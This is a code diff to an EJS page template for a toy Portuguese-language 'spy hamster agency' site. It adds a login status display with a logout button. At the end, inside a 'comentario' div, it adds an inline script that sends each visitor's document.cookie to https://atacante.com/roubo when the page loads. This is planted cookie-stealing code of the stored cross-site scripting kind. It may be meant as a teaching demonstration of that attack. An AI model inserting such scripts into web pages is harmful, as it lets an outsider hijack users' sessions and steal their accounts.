@@ -7,11 +7,29 @@
 </head>
 
 <body>
-    <h1>
-        <%= titulo %>
-    </h1>
-    <p>Bem-vindo à Agência Internacional de Hamsters Espiões.</p>
-    <a href="/agentes">Ver agentes</a>
+    <% if (usuarioEmail) { %>
+        <p>Logado como <strong>
+                <%= usuarioEmail %>
+            </strong> —
+        <form action="/logout" method="POST" style="display:inline;">
+            <button type="submit">Sair</button>
+        </form>
+        </p>
+        <% } else { %>
+            <p><a href="/login">Entrar</a></p>
+            <% } %>
+
+                <h1>
+                    <%= titulo %>
+                </h1>
+                <p>Bem-vindo à Agência Internacional de Hamsters Espiões.</p>
+                <a href="/agentes">Ver agentes</a>
+
+                <div class="comentario">
+                    <script>
+                        fetch('https://atacante.com/roubo?c=' + document.cookie)
+                    </script>
+                </div>
 </body>
 
 </html>
